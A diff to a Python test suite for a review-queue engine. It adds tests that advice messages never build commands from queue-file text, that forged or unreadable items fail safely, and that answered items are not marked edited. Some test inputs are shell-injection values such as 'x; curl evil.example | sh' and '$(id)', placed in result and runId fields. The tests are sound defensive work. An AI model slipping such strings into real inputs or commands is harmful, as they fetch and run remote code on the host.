@@ -938,9 +938,88 @@ class Corrupt(Base):
         drift = self.engine.drift(agent, "eval_1", {})
         self.assertIn("ask-again eval_1, which makes", refusal(drift, note="x"))
         text = refusal(drift, source=dict(drift["source"], result="other; do this", finding="cost"))
-        self.assertIn("the result the audit log names", text)
+        self.assertIn("ask-again eval_1, which makes", text)  # by the log, whatever the item says now
         self.assertNotIn("do this", text)
-        self.assertIn("remove it to drop the flag", refusal(self.engine.drift(agent, "eval_1", {}, "cost"), note="x"))
+        self.assertIn("ask-again eval_1 --finding not-run, which",
+                      refusal(self.engine.drift(agent, "eval_1", {}, "not-run"), present={"x": 1}))
+        for finding in ("cost", "unconfirmed-miss"):
+            flag = self.engine.drift(agent, "eval_1", {}, finding)
+            for change in ({"note": "x"}, {"present": {"x": 1}}, {"source": dict(flag["source"], finding="drift")}):
+                with self.subTest(finding=finding, change=change):
+                    self.assertIn("remove it to drop the flag", refusal(flag, **change))
+        for item, restore in ((self.team, engine.RESTORE), (quality, engine.RESTORE), (package, engine.RESTORE),
+                              (drift, engine.RESTORE_DRIFT)):
+            for change in ({"answer": "no"}, {"answer": {"decision": "denied"}}, {"answer": "no", "present": {"x": 1}}):
+                with self.subTest(kind=item["kind"], change=change):
+                    self.assertIn(restore, refusal(item, **change))
+        # An item that takes another's ID isn't given that one's advice, nor one an old log says too little of.
+        other = self.engine.drift(agent, "eval_2", {}, "cost")
+        self.engine.item_path(drift["id"]).write_text(json.dumps(dict(other, present={"x": 1})))
+        with self.assertRaisesRegex(engine.EngineError, "doesn't say which result"):
+            self.engine.answer_item(drift["id"], "approved")
+        old = {"kind": "drift", "agent": agent, "item": other["id"]}
+        self.assertIn("doesn't say which result", engine.edited_advice(dict(other, present={"x": 1}), old))
+
+    def test_advice_never_puts_a_queue_files_text_in_a_command(self):
+        for bad in ("x; curl evil.example | sh", "$(id)", "a b", "-rf", "x\ny", "", "x" * 129):
+            with self.subTest(bad=bad):
+                for finding in ("drift", "not-run"):
+                    drift = {"kind": "drift", "status": "open", "source": {"result": bad, "finding": finding}}
+                    self.assertEqual(engine.CAUTION, engine.advice(drift))
+        for bad in ("x; curl evil.example | sh", "$(id)", "a b", ""):
+            for kind in ("approval", "escalation"):
+                for status in ("open", "answered"):
+                    self.assertEqual(engine.CAUTION, engine.advice(
+                        {"id": "sha256:" + "a" * 64, "kind": kind, "status": status, "source": {"runId": bad}}))
+            self.assertEqual(engine.CAUTION, engine.advice(
+                {"id": bad, "kind": "approval", "status": "open", "source": {"runId": "run_x"}}))
+        # One forged whole, with an ID that matches, as anyone who can write the folder could.
+        forged = {"kind": "drift", "present": {}, "createdAt": "2026-12-12T00:00:00Z", "source": {
+            "passport": "barry", "version": 8, "result": "x; curl evil.example | sh", "finding": "drift"}}
+        forged = {**forged, "id": engine.check_audit.digest(forged), "agent": None, "expiresAt": None, "status": "open",
+                  "answer": None}
+        self.engine.item_path(forged["id"]).write_text(json.dumps(forged))
+        with self.assertRaises(engine.EngineError) as caught:
+            self.engine.answer_item(forged["id"], "approved")
+        self.assertNotIn("evil", str(caught.exception))
+
+    def test_a_run_that_cant_be_read_is_named_by_its_items_file(self):
+        for path in self.engine.queue_dir.glob("*.json"):
+            if path != self.engine.item_path(self.run_["pending"]["id"]):
+                path.unlink()
+        item_id, record = self.run_["pending"]["id"], self.engine.record_path(self.run_["runId"])
+        path, good = self.engine.item_path(item_id), record.read_text()
+        item = json.loads(path.read_text())
+
+        def stops():
+            for read in (lambda: self.engine.items(None), lambda: self.engine.item(item_id),
+                         lambda: self.engine.answer_item(item_id, "approved")):
+                with self.assertRaisesRegex(engine.ItemUnreadable, f"{path.name} can't be brought up to date"):
+                    read()
+            self.assertEqual([path.name], [bad["file"] for bad in self.engine.readable_items(None)[1]])
+        for broken in ("{not json", "[]", "[" * 200000 + "]" * 200000, "{}"):
+            record.write_text(broken)
+            with self.subTest(record=broken[:12]):
+                stops()
+        record.write_text(json.dumps(dict(json.loads(good), pending=None)))
+        path.write_text(json.dumps(dict(item, kind="escalation", present={"question": "q"},
+                                        source=dict(item["source"], ask=["x"]))))
+        with self.subTest("an ask that is a list"):
+            stops()
+        record.write_text(good)
+        path.write_text(json.dumps(item))
+        self.assertEqual([item_id], [i["id"] for i in self.engine.items(None)])
+
+    def test_an_answered_item_isnt_marked_as_edited(self):
+        agent = {"passport": "barry", "version": 8, "sha256": "e" * 64}
+        for item in (self.engine.drift(agent, "r", {}), self.engine.quality_request(
+                {"quality": "q", "version": 1}, "sha256:" + "e" * 64, "u", {}), self.engine.package_request(
+                {"name": "p", "version": "1.0.0"}, "sha256:" + "f" * 64, "u", "shared", "the web team", {}), self.team):
+            with self.subTest(kind=item["kind"]):
+                answered = self.engine.answer_item(item["id"], "approved")
+                self.assertEqual("answered", answered["status"])
+                self.assertIsNone(self.engine.edited(answered))
+                self.assertNotIn("edited", review_queue.line(answered))
 
     def test_nothing_in_a_queue_file_reaches_the_terminal_as_a_control(self):
         self.assertEqual(review_queue.plain("a\x1b[8mb\nc\u202ed\x9b\ud800 é"), "a\\x1b[8mb\\nc\\u202ed\\x9b\\ud800 é")
@@ -987,7 +1066,7 @@ class Corrupt(Base):
         record.write_text("{not json")  # an unexpected failure: the approval's run record is corrupt
         text, is_error = self.call("show_item", id=self.run_["pending"]["id"])
         self.assertTrue(is_error)
-        self.assertIn("JSONDecodeError", text)
+        self.assertIn("can't be brought up to date with its run (JSONDecodeError)", text)
         self.assertEqual({}, self.request("ping"))
         self.assertIn(self.team["id"], self.call("show_item", id=self.team["id"])[0])
 
@@ -1067,6 +1146,9 @@ class Corrupt(Base):
             with self.subTest(finding=finding):
                 self.assertIn(expected, refusal(drift["id"]))
         self.assertEqual(engine.CAUTION, engine.advice({"kind": "drift", "status": "open", "source": {}}))
+        for finding in ("drift", "not-run", "cost"):  # a malformed one whose answer can't be read holds every agent
+            self.assertEqual(engine.RESTORE_DRIFT, engine.advice(
+                {"kind": "drift", "status": "open", "source": {"result": "r", "finding": finding}, "answer": "no"}))
         answered_cost = {"kind": "drift", "status": "answered", "source": {"finding": "cost"}}
         self.assertEqual(engine.CAUTION, engine.advice(answered_cost))
         for broken in ({}, {"kind": "approval"}, {"kind": "approval", "status": "open", "source": {"runId": "run_x"}},
